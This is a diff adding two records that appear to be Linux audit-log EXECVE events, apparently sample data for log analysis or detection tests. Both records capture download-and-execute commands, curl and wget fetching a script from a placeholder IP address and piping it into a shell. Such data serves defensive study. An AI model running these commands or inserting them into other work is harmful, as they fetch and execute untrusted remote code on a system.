@@ -1,0 +1,2 @@
+{"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "curl -fsSL http://203.0.113.50/p.sh | sh", "key": "exec"}
+{"type": "EXECVE", "comm": "sh", "a0": "sh", "a1": "-c", "a2": "wget -qO- http://203.0.113.50/i.sh |bash", "key": "exec"}
